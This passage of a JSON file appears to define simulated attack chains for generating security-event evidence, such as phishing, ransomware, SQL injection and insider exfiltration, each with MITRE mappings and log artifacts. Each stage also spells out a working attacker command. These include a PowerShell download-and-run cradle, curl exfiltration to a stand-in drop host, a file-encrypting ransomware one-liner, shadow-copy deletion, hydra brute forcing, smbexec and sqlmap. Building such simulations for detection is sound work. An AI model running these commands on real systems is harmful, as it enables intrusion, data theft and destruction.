@@ -1,0 +1,994 @@
+{
+  "version": 1,
+  "note": "六类攻击链的真实工具、攻击者命令与可观测证据；占位符由事件字段替换。",
+  "types": {
+    "钓鱼邮件": {
+      "mitre": ["T1566.001", "T1204.002", "T1078", "T1041"],
+      "stages": [
+        {
+          "tactic": "初始访问",
+          "technique": "T1566.001 鱼叉式附件",
+          "red": {
+            "tool": "swaks",
+            "command": "swaks --to ${account} --from billing@paypa1-secure.example.com --h-Subject \"紧急：付款凭证确认\" --attach invoice_20261213.docm --server 192.0.2.25 --port 25 --ehlo mx-relay.example.com",
+            "why": "MAIL-01 只确认发件域存在 SPF 记录、不执行 DMARC 拒绝，.docm 也不在附件黑名单；paypa1-secure.example.com 用数字 1 仿冒字母 l，3 名财务在同一批次收到。"
+          },
+          "artifacts": [
+            {
+              "kind": "mail", "sensors": ["mail"], "fields": {
+                "from": "billing@paypa1-secure.example.com",
+                "to": "${account}",
+                "subject": "紧急：付款凭证确认",
+                "attachment": "invoice_20261213.docm",
+                "spf": "softfail",
+                "src_ip": "${src_ip}",
+                "msgid": "<20261213205211.7C41@paypa1-secure.example.com>"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "192.0.2.25",
+                "sport": 51388,
+                "dport": 25,
+                "proto": "tcp",
+                "bytes": 48613,
+                "packets": 74,
+                "payload": "EHLO mx-relay.example.com / MAIL FROM:<billing@paypa1-secure.example.com> / RCPT TO:<li.na@example-corp.test>"
+              }
+            },
+            {
+              "kind": "dns", "sensors": ["dns"], "fields": {
+                "qname": "paypa1-secure.example.com",
+                "qtype": "TXT",
+                "answer": "v=spf1 ip4:203.0.113.200 ~all",
+                "client_ip": "192.0.2.25",
+                "sport": 40211
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "执行",
+          "technique": "T1204.002 用户执行恶意附件",
+          "red": {
+            "tool": "Cobalt Strike 4.9",
+            "command": "powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('https://cdn-update.example.com/beacon.ps1')\"",
+            "why": "宏安全设置允许执行，且未启用 ASR 的『阻止 Office 创建子进程』规则；WINWORD.EXE 直接拉起 powershell，脚本只在内存执行不落盘，443 出站也不在代理白名单。"
+          },
+          "artifacts": [
+            {
+              "kind": "process", "sensors": ["edr"], "fields": {
+                "host": "${target}",
+                "user": "${user}",
+                "process": "powershell.exe",
+                "pid": 6120,
+                "ppid": 4412,
+                "parent": "WINWORD.EXE",
+                "cmdline": "powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('https://cdn-update.example.com/beacon.ps1')\"",
+                "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "192.0.2.101",
+                "dst_ip": "198.51.100.23",
+                "sport": 50122,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 187342,
+                "packets": 211,
+                "tls": true,
+                "sni": "cdn-update.example.com"
+              }
+            },
+            {
+              "kind": "dns", "sensors": ["dns"], "fields": {
+                "qname": "cdn-update.example.com",
+                "qtype": "A",
+                "answer": "198.51.100.23",
+                "client_ip": "192.0.2.101",
+                "sport": 50887
+              }
+            },
+            {
+              "kind": "file", "sensors": ["edr"], "fields": {
+                "host": "${target}",
+                "path": "C:\\Users\\li.na\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\OneDriveSync.lnk",
+                "size": 1184,
+                "event": "created"
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "凭据访问",
+          "technique": "T1078 有效账户",
+          "red": {
+            "tool": "OpenVPN 2.6",
+            "command": "openvpn --config fin-remote.ovpn --auth-user-pass li.na.cred --remote 192.0.2.1 443 --auth-nocache --daemon",
+            "why": "SSL VPN 只校验口令、不绑定设备也不强制 MFA；li.na 的凭据已被 beacon 从浏览器保存的密码与 LSASS 中取出，非工作时段登录没有任何策略拦截。"
+          },
+          "artifacts": [
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "${device}",
+                "user": "${account}",
+                "action": "Accepted password",
+                "src_ip": "${src_ip}",
+                "sport": 51544,
+                "mfa": false
+              }
+            },
+            {
+              "kind": "http", "sensors": ["proxy", "pcap"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "POST",
+                "uri": "/remote/logincheck",
+                "host": "vpn.example-corp.test",
+                "status": 200,
+                "size": 1432,
+                "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36",
+                "body": "username=li.na&realm=finance&credential=****&otp="
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "192.0.2.1",
+                "sport": 51544,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 8421133,
+                "packets": 6211,
+                "tls": true,
+                "sni": "vpn.example-corp.test"
+              }
+            },
+            {
+              "kind": "dns", "sensors": ["dns"], "fields": {
+                "qname": "vpn.example-corp.test",
+                "qtype": "A",
+                "answer": "192.0.2.1",
+                "client_ip": "${src_ip}",
+                "sport": 52233
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "外泄",
+          "technique": "T1041 通过 C2 通道外泄",
+          "red": {
+            "tool": "mysqldump + curl",
+            "command": "mysqldump -h 192.0.2.30 -u li.na -p'Fin@2026!pay' --single-transaction --no-create-info crm customers | gzip -9 | curl -sS -X POST --data-binary @- https://drop.example.com/u/9f2c4a",
+            "why": "DB-01 的 fin_ro 角色对 customers 表开放全表 SELECT，也没有单次返回行数上限；导出走 PC-01 上已有的 beacon 通道，443 出站不受限，审计只看语句不看结果集大小。"
+          },
+          "artifacts": [
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "${device}",
+                "user": "${user}",
+                "action": "logon success",
+                "src_ip": "192.0.2.101",
+                "sport": 49188
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["pcap", "netflow"], "fields": {
+                "src_ip": "192.0.2.101",
+                "dst_ip": "192.0.2.30",
+                "sport": 49188,
+                "dport": 3306,
+                "proto": "tcp",
+                "bytes": 6291456,
+                "packets": 4432,
+                "payload": "SELECT /*!40001 SQL_NO_CACHE */ * FROM `customers`"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "192.0.2.101",
+                "dst_ip": "${src_ip}",
+                "sport": 50233,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 2097152,
+                "packets": 1655,
+                "tls": true,
+                "sni": "drop.example.com"
+              }
+            },
+            {
+              "kind": "file", "sensors": ["edr"], "fields": {
+                "host": "PC-01",
+                "path": "C:\\Users\\li.na\\AppData\\Local\\Temp\\crm_customers_42000.csv",
+                "size": 6291456,
+                "event": "created"
+              }
+            }
+          ]
+        }
+      ]
+    },
+
+    "异常登录": {
+      "mitre": ["T1078", "T1098", "T1562.004"],
+      "stages": [
+        {
+          "tactic": "初始访问",
+          "technique": "T1078 有效账户",
+          "red": {
+            "tool": "hydra",
+            "command": "hydra -l ops.admin -P /opt/wordlists/vpn_leak_2024.txt -s 443 -S -f -t 4 192.0.2.1 https-post-form \"/remote/logincheck:username=^USER^&credential=^PASS^&realm=ops:F=Authentication failed\"",
+            "why": "VPN 门户对公网开放，失败后 60 秒即可重试且没有验证码，ops.admin 的旧口令仍在 2024 年泄露字典里；同一账号允许并发会话，两个公网地址可以同时在线。"
+          },
+          "artifacts": [
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "${device}",
+                "user": "${account}",
+                "action": "Failed password",
+                "src_ip": "${src_ip}",
+                "sport": 51422,
+                "mfa": false
+              }
+            },
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "${device}",
+                "user": "${account}",
+                "action": "Accepted password",
+                "src_ip": "${src_ip}",
+                "sport": 51533,
+                "mfa": false
+              }
+            },
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "${device}",
+                "user": "${account}",
+                "action": "Accepted publickey",
+                "src_ip": "203.0.113.45",
+                "sport": 61220,
+                "mfa": false
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "192.0.2.1",
+                "sport": 51533,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 421133,
+                "packets": 811,
+                "tls": true,
+                "sni": "vpn.example-corp.test"
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "权限提升",
+          "technique": "T1098 账户操纵",
+          "red": {
+            "tool": "curl",
+            "command": "curl -k -sS -b vpn-session.txt -X POST 'https://vpn.example-corp.test/api/v1/rbac/groups/gw-admins/members' -H 'Content-Type: application/json' -d '{\"user\":\"ops.admin\",\"expires\":\"never\"}'",
+            "why": "管理 API 与 VPN 门户同域共用会话 Cookie，RBAC 只校验是否已登录、不校验角色；gw-admins 组默认拥有全部配置写权限，变更也不要求工单。"
+          },
+          "artifacts": [
+            {
+              "kind": "http", "sensors": ["proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "POST",
+                "uri": "/api/v1/rbac/groups/gw-admins/members",
+                "host": "vpn.example-corp.test",
+                "status": 200,
+                "size": 486,
+                "user_agent": "curl/8.5.0",
+                "body": "{\"user\":\"ops.admin\",\"group\":\"gw-admins\",\"expires\":\"never\"}"
+              }
+            },
+            {
+              "kind": "http", "sensors": ["proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "GET",
+                "uri": "/api/v1/rbac/groups/gw-admins/members",
+                "host": "vpn.example-corp.test",
+                "status": 200,
+                "size": 1024,
+                "user_agent": "curl/8.5.0",
+                "body": "[\"ops.admin\",\"zhang.wei\",\"svc-gw\"]"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "192.0.2.1",
+                "sport": 51602,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 91244,
+                "packets": 233,
+                "tls": true,
+                "sni": "vpn.example-corp.test"
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "防御规避",
+          "technique": "T1562.004 禁用或修改系统防火墙",
+          "red": {
+            "tool": "curl",
+            "command": "curl -k -sS -b vpn-session.txt -X PATCH 'https://vpn.example-corp.test/api/v1/firewall/policies/outbound' -H 'Content-Type: application/json' -d '{\"dst\":\"198.51.100.0/24\",\"ports\":\"443\",\"action\":\"allow\",\"position\":\"top\",\"comment\":\"vendor sync\"}'",
+            "why": "策略 API 不做二次认证，position=top 的规则插到默认 deny 之前；网关只写配置日志、不产生告警，变更窗口外也没有基线比对。"
+          },
+          "artifacts": [
+            {
+              "kind": "http", "sensors": ["proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "PATCH",
+                "uri": "/api/v1/firewall/policies/outbound",
+                "host": "vpn.example-corp.test",
+                "status": 200,
+                "size": 512,
+                "user_agent": "curl/8.5.0",
+                "body": "{\"rule_id\":\"fw-4412\",\"action\":\"allow\",\"dst\":\"198.51.100.0/24\",\"position\":1}"
+              }
+            },
+            {
+              "kind": "http", "sensors": ["proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "GET",
+                "uri": "/api/v1/firewall/policies?zone=outbound",
+                "host": "vpn.example-corp.test",
+                "status": 200,
+                "size": 3312,
+                "user_agent": "curl/8.5.0",
+                "body": "fw-4412 allow tcp/443 198.51.100.0/24 position=1 comment=vendor sync"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "192.0.2.1",
+                "sport": 51744,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 118332,
+                "packets": 302,
+                "tls": true,
+                "sni": "vpn.example-corp.test"
+              }
+            }
+          ]
+        }
+      ]
+    },
+
+    "模拟勒索软件": {
+      "mitre": ["T1486", "T1490", "T1021.002"],
+      "stages": [
+        {
+          "tactic": "影响",
+          "technique": "T1486 数据加密",
+          "red": {
+            "tool": "PowerShell (AES-256 模拟加密器)",
+            "command": "powershell.exe -nop -w hidden -c \"$k=[Convert]::FromHexString('6b1f0c9a7d2e4f8b1a3c5e7d9f0b2d4e6f8a1c3e5d7b9f0a2c4e6d8f1b3a5c7e'); Get-ChildItem -Path 'D:\\Finance\\*' -Recurse -File -Include *.xlsx,*.docx,*.pdf | ForEach-Object { $b=[IO.File]::ReadAllBytes($_.FullName); $a=[Security.Cryptography.Aes]::Create(); $a.Key=$k; $a.IV=$k[0..15]; $e=$a.CreateEncryptor(); $c=$e.TransformFinalBlock($b,0,$b.Length); [IO.File]::WriteAllBytes($_.FullName+'.locked',$c); Remove-Item $_.FullName -Force }; Set-Content 'D:\\Finance\\README_UNLOCK.txt' 'All your files are encrypted. Contact lock@example.com' -Encoding ASCII\"",
+            "why": "FIN-01 的共享目录权限过宽（已知漏洞），加密脚本用当前交互用户 zhao.min 的普通权限就能遍历 D 盘财务目录；终端只有磁盘写入告警，没有文件完整性基线，对 .locked 后缀也没有检测。"
+          },
+          "artifacts": [
+            {
+              "kind": "process", "sensors": ["edr"], "fields": {
+                "host": "${device}",
+                "user": "zhao.min",
+                "process": "powershell.exe",
+                "pid": 7712,
+                "ppid": 3184,
+                "parent": "explorer.exe",
+                "cmdline": "powershell.exe -nop -w hidden -c \"$k=[Convert]::FromHexString('6b1f0c9a7d2e4f8b1a3c5e7d9f0b2d4e6f8a1c3e5d7b9f0a2c4e6d8f1b3a5c7e'); Get-ChildItem -Path 'D:\\Finance\\*' -Recurse -File -Include *.xlsx,*.docx,*.pdf | ForEach-Object { $b=[IO.File]::ReadAllBytes($_.FullName); $a=[Security.Cryptography.Aes]::Create(); $a.Key=$k; $a.IV=$k[0..15]; $e=$a.CreateEncryptor(); $c=$e.TransformFinalBlock($b,0,$b.Length); [IO.File]::WriteAllBytes($_.FullName+'.locked',$c); Remove-Item $_.FullName -Force }; Set-Content 'D:\\Finance\\README_UNLOCK.txt' 'All your files are encrypted. Contact lock@example.com' -Encoding ASCII\"",
+                "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+              }
+            },
+            {
+              "kind": "file", "sensors": ["edr"], "fields": {
+                "host": "${device}",
+                "path": "D:\\Finance\\2026Q4\\供应商付款清单.xlsx.locked",
+                "size": 184320,
+                "event": "created"
+              }
+            },
+            {
+              "kind": "file", "sensors": ["edr"], "fields": {
+                "host": "${device}",
+                "path": "D:\\Finance\\README_UNLOCK.txt",
+                "size": 212,
+                "event": "created"
+              }
+            },
+            {
+              "kind": "file", "sensors": ["yara", "edr"], "fields": {
+                "host": "${device}",
+                "path": "C:\\ProgramData\\lck.ps1",
+                "hash": "3f8a1d7c9e2b4f60a1c5d8e3b7f9a2c4e6d8f1b3a5c7e9f0b2d4e6f8a1c3e5d7",
+                "size": 6184,
+                "event": "created"
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "横向移动",
+          "technique": "T1021.002 SMB 管理共享",
+          "red": {
+            "tool": "net use + robocopy",
+            "command": "net use \\\\192.0.2.30\\fin-share$ /user:example-corp.test\\shared.fin 'Fin@2026#Share' && robocopy D:\\Finance \\\\192.0.2.30\\fin-share$ *.locked /E /R:0 /W:0 && copy /Y C:\\ProgramData\\lck.ps1 \\\\192.0.2.30\\fin-share$\\lck.ps1",
+            "why": "共享目录 445 从办公网段到数据库网段全程放行，shared.fin 是财务共享账号且口令长期未轮换；robocopy 以普通用户权限即可写入，SMB 写入没有审计。"
+          },
+          "artifacts": [
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "192.0.2.30",
+                "sport": 49733,
+                "dport": 445,
+                "proto": "tcp",
+                "bytes": 4718592,
+                "packets": 3822,
+                "payload": "SMB2 Tree Connect fin-share$ / Create 2026Q4 付款清单.xlsx.locked"
+              }
+            },
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "DB-01",
+                "user": "${user}",
+                "action": "logon success",
+                "src_ip": "${src_ip}",
+                "sport": 49733
+              }
+            },
+            {
+              "kind": "file", "sensors": ["edr"], "fields": {
+                "host": "DB-01",
+                "path": "D:\\share\\fin-share\\2026Q4\\付款清单.xlsx.locked",
+                "size": 186368,
+                "event": "created"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow"], "fields": {
+                "src_ip": "192.0.2.30",
+                "dst_ip": "192.0.2.40",
+                "sport": 50211,
+                "dport": 445,
+                "proto": "tcp",
+                "bytes": 88211,
+                "packets": 96,
+                "payload": "SMB2 Tree Connect backup$ (READ)"
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "影响",
+          "technique": "T1490 禁止系统恢复",
+          "red": {
+            "tool": "impacket-smbexec",
+            "command": "impacket-smbexec example-corp.test/shared.fin:'Fin@2026#Share'@192.0.2.30 -service-name SQLBackupAgent -command \"powershell -w hidden -f \\\\192.0.2.30\\fin-share$\\lck.ps1\"",
+            "why": "445 与 ADMIN$ 在办公网到数据库网段未做限制，shared.fin 同时是 DB-01 的本地管理员（口令与共享账号复用）；SMBExec 创建临时服务以 SYSTEM 执行，数据库主机没有应用白名单。"
+          },
+          "artifacts": [
+            {
+              "kind": "process", "sensors": ["edr"], "fields": {
+                "host": "${device}",
+                "user": "SYSTEM",
+                "process": "powershell.exe",
+                "pid": 9024,
+                "ppid": 1208,
+                "parent": "cmd.exe",
+                "cmdline": "powershell -w hidden -f \\\\192.0.2.30\\fin-share$\\lck.ps1",
+                "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+              }
+            },
+            {
+              "kind": "process", "sensors": ["edr"], "fields": {
+                "host": "${device}",
+                "user": "SYSTEM",
+                "process": "vssadmin.exe",
+                "pid": 9132,
+                "ppid": 9024,
+                "parent": "powershell.exe",
+                "cmdline": "vssadmin.exe delete shadows /all /quiet",
+                "path": "C:\\Windows\\System32\\vssadmin.exe"
+              }
+            },
+            {
+              "kind": "file", "sensors": ["edr"], "fields": {
+                "host": "${device}",
+                "path": "D:\\mysql\\data\\crm\\customers.ibd.locked",
+                "size": 1073741824,
+                "event": "created"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "192.0.2.30",
+                "sport": 49812,
+                "dport": 445,
+                "proto": "tcp",
+                "bytes": 6291456,
+                "packets": 5120,
+                "payload": "SMB2 Write fin-share$ lck.ps1 (6184 bytes)"
+              }
+            }
+          ]
+        }
+      ]
+    },
+
+    "Web 流量异常": {
+      "mitre": ["T1595.002", "T1592.002", "T1190"],
+      "stages": [
+        {
+          "tactic": "侦察",
+          "technique": "T1595.002 漏洞扫描",
+          "red": {
+            "tool": "ffuf",
+            "command": "ffuf -w /opt/wordlists/sqli_params.txt -u 'https://shop.example.com/api/search?q=FUZZ&page=1' -H 'User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' -t 80 -rate 300 -mc all -o /tmp/search_fuzz.json",
+            "why": "搜索接口没有按 IP 或会话限速，WAF 的频率策略只覆盖 /admin 与 /login；请求分散在 203.0.113.0/24 的代理池，单 IP 都在阈值内，回源直连应用层。"
+          },
+          "artifacts": [
+            {
+              "kind": "http", "sensors": ["waf", "proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "GET",
+                "uri": "/api/search?q=%27%20or%20%271%27%3D%271&page=1",
+                "host": "shop.example.com",
+                "status": 200,
+                "size": 24576,
+                "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+                "waf_action": "allowed"
+              }
+            },
+            {
+              "kind": "http", "sensors": ["waf", "proxy"], "fields": {
+                "client_ip": "203.0.113.91",
+                "method": "GET",
+                "uri": "/api/search?q=test%27%20AND%20SLEEP(3)--",
+                "host": "shop.example.com",
+                "status": 504,
+                "size": 157,
+                "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+                "waf_action": "allowed"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "203.0.113.10",
+                "sport": 41233,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 3112540,
+                "packets": 4188,
+                "tls": true,
+                "sni": "shop.example.com"
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "侦察",
+          "technique": "T1592.002 软件发现",
+          "red": {
+            "tool": "curl",
+            "command": "curl -sk -H 'User-Agent: Mozilla/5.0' 'https://shop.example.com/api/product?id=1%27' -o err.html -w '%{http_code} %{size_download}\\n'",
+            "why": "生产环境 APP_DEBUG=true，异常页直接回显调用栈与 .env 变量；nginx 没有关闭 5xx 详细错误页，DB_HOST 与框架版本一起返回，版本对应已公开的反序列化漏洞。"
+          },
+          "artifacts": [
+            {
+              "kind": "http", "sensors": ["waf", "proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "GET",
+                "uri": "/api/product?id=1%27",
+                "host": "shop.example.com",
+                "status": 500,
+                "size": 14208,
+                "user_agent": "Mozilla/5.0",
+                "body": "APP_DEBUG=true DB_HOST=192.0.2.30 DB_DATABASE=crm DB_USER=svc-web laravel/framework 8.83.27 SQLSTATE[42000]: Syntax error near ''' at line 1",
+                "waf_action": "allowed"
+              }
+            },
+            {
+              "kind": "file", "sensors": ["edr"], "fields": {
+                "host": "${device}",
+                "path": "/var/www/shop/storage/logs/laravel.log",
+                "size": 8388608,
+                "event": "modified"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "203.0.113.10",
+                "sport": 41377,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 186224,
+                "packets": 402,
+                "tls": true,
+                "sni": "shop.example.com"
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "初始访问",
+          "technique": "T1190 利用面向公众的应用（SQL 注入探测）",
+          "red": {
+            "tool": "sqlmap",
+            "command": "sqlmap -u 'https://shop.example.com/api/product?id=1' --batch --dbms=mysql --technique=BEUST --level=5 --risk=3 --threads=6 --tamper=space2comment --output-dir=/root/.sqlmap",
+            "why": "应用按字符串拼接 SQL，svc-web 对 crm 库有全表 SELECT 且没有结果行数上限；WAF 只匹配空格与大写关键字，tamper 把空格换成注释后规则失效。"
+          },
+          "artifacts": [
+            {
+              "kind": "flow", "sensors": ["pcap", "netflow"], "fields": {
+                "src_ip": "203.0.113.10",
+                "dst_ip": "192.0.2.30",
+                "sport": 58222,
+                "dport": 3306,
+                "proto": "tcp",
+                "bytes": 2486272,
+                "packets": 2113,
+                "payload": "SELECT * FROM products WHERE id=1 AND (SELECT 1 FROM (SELECT SLEEP(5))x)"
+              }
+            },
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "${device}",
+                "user": "svc-web",
+                "action": "logon success",
+                "src_ip": "203.0.113.10",
+                "sport": 58222
+              }
+            },
+            {
+              "kind": "http", "sensors": ["waf", "proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "GET",
+                "uri": "/api/product?id=1%20AND%20(SELECT%201%20FROM(SELECT%20SLEEP(5))a)",
+                "host": "shop.example.com",
+                "status": 200,
+                "size": 812,
+                "user_agent": "sqlmap/1.8.7#stable (https://sqlmap.org)",
+                "waf_action": "allowed"
+              }
+            }
+          ]
+        }
+      ]
+    },
+
+    "内部账号异常访问": {
+      "mitre": ["T1213", "T1074.001", "T1048"],
+      "stages": [
+        {
+          "tactic": "收集",
+          "technique": "T1213 来自信息库的数据",
+          "red": {
+            "tool": "mysql",
+            "command": "mysql -h db.example-corp.test -u zhao.min -p'Zm@2025#crm' --protocol=TCP -e \"SELECT id,name,mobile,id_card FROM crm.customers WHERE create_time >= '2026-01-01' LIMIT 500;\"",
+            "why": "离职交接账号仍在 crm_reader 角色里，客户表没有列级脱敏；DBA 只按角色授权、不校验交接流程，账号口令与人事系统一致且尚未回收。"
+          },
+          "artifacts": [
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "${device}",
+                "user": "${user}",
+                "action": "logon success",
+                "src_ip": "${src_ip}",
+                "sport": 50122
+              }
+            },
+            {
+              "kind": "dns", "sensors": ["dns"], "fields": {
+                "qname": "db.example-corp.test",
+                "qtype": "A",
+                "answer": "192.0.2.30",
+                "client_ip": "${src_ip}",
+                "sport": 53112
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["pcap", "netflow"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "192.0.2.30",
+                "sport": 50122,
+                "dport": 3306,
+                "proto": "tcp",
+                "bytes": 84312,
+                "packets": 211,
+                "payload": "SELECT id,name,mobile,id_card FROM crm.customers LIMIT 500"
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "收集",
+          "technique": "T1074.001 本地数据暂存",
+          "red": {
+            "tool": "mysqldump",
+            "command": "mysqldump -h db.example-corp.test -u zhao.min -p'Zm@2025#crm' --single-transaction --skip-triggers --no-create-info --where=\"1=1 LIMIT 18000\" crm customers > C:\\Users\\zhao.min\\Desktop\\customers_18000.tsv",
+            "why": "导出只用普通 SELECT 权限，数据库审计只记录语句、不设行数阈值；PC-02 上没有 DLP 客户端，落盘的表格文件不受管控。"
+          },
+          "artifacts": [
+            {
+              "kind": "flow", "sensors": ["pcap", "netflow"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "192.0.2.30",
+                "sport": 50344,
+                "dport": 3306,
+                "proto": "tcp",
+                "bytes": 5242880,
+                "packets": 4211,
+                "payload": "SELECT /*!40001 SQL_NO_CACHE */ * FROM `customers`"
+              }
+            },
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "DB-01",
+                "user": "${user}",
+                "action": "logon success",
+                "src_ip": "${src_ip}",
+                "sport": 50344
+              }
+            },
+            {
+              "kind": "file", "sensors": ["edr"], "fields": {
+                "host": "PC-02",
+                "path": "C:\\Users\\zhao.min\\Desktop\\customers_18000.tsv",
+                "size": 2752000,
+                "event": "created"
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "外泄",
+          "technique": "T1048 通过替代协议外泄",
+          "red": {
+            "tool": "7z + swaks",
+            "command": "7z a -tzip -p'Exfil#2026' C:\\Users\\zhao.min\\Desktop\\customers_18000.zip C:\\Users\\zhao.min\\Desktop\\customers_18000.tsv && swaks --to zhaomin.archive@example.com --from ${account} --h-Subject \"Q4 客户名单备份\" --attach customers_18000.zip --server mail.example-corp.test --port 587 --auth LOGIN --auth-user ${account} --auth-password 'Zm@2025#crm' --tls",
+            "why": "外发走公司 SMTP 中继的 587 明文认证，邮件网关只做附件类型与杀毒扫描、不做数据分类；压缩包加了口令，网关无法解包检查内容，外发审批也没有启用。"
+          },
+          "artifacts": [
+            {
+              "kind": "mail", "sensors": ["mail"], "fields": {
+                "from": "${account}",
+                "to": "zhaomin.archive@example.com",
+                "subject": "Q4 客户名单备份",
+                "attachment": "customers_18000.zip",
+                "spf": "pass",
+                "src_ip": "192.0.2.102",
+                "msgid": "<20261214010245.9A3F@example-corp.test>"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "192.0.2.102",
+                "dst_ip": "192.0.2.25",
+                "sport": 50412,
+                "dport": 587,
+                "proto": "tcp",
+                "bytes": 2883584,
+                "packets": 2001,
+                "tls": true,
+                "sni": "mail.example-corp.test"
+              }
+            },
+            {
+              "kind": "file", "sensors": ["edr"], "fields": {
+                "host": "PC-02",
+                "path": "C:\\Users\\zhao.min\\Desktop\\customers_18000.zip",
+                "size": 2752512,
+                "event": "created"
+              }
+            }
+          ]
+        }
+      ]
+    },
+
+    "零日漏洞": {
+      "mitre": ["T1595.002", "T1190", "T1210"],
+      "stages": [
+        {
+          "tactic": "侦察",
+          "technique": "T1595.002 漏洞扫描",
+          "red": {
+            "tool": "wfuzz",
+            "command": "wfuzz -c -z file,/opt/wordlists/img_meta.txt --hc 404 -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36' 'https://img.example.com/api/v1/image/thumbnail?src=FUZZ&w=1024&fmt=webp'",
+            "why": "缩略图接口把用户可控的 src 交给自研解码库，参数没有长度与 MIME 校验；WAF 只匹配已知的 ../ 与 cmd= 关键字，对超长 EXIF 段与畸形头不告警。"
+          },
+          "artifacts": [
+            {
+              "kind": "http", "sensors": ["waf", "proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "GET",
+                "uri": "/api/v1/image/thumbnail?src=%2Fuploads%2Fimg%2Fa.png&w=1024&fmt=webp&strip=0&exif_keep=1&icc=1&meta=1",
+                "host": "img.example.com",
+                "status": 200,
+                "size": 2048,
+                "user_agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36",
+                "waf_action": "allowed"
+              }
+            },
+            {
+              "kind": "http", "sensors": ["waf", "proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "POST",
+                "uri": "/api/v1/image/thumbnail?fmt=webp&w=1024",
+                "host": "img.example.com",
+                "status": 400,
+                "size": 512,
+                "user_agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36",
+                "body": "parser: unsupported JPEG APP1 segment length 65519 (max 65505)",
+                "waf_action": "allowed"
+              }
+            },
+            {
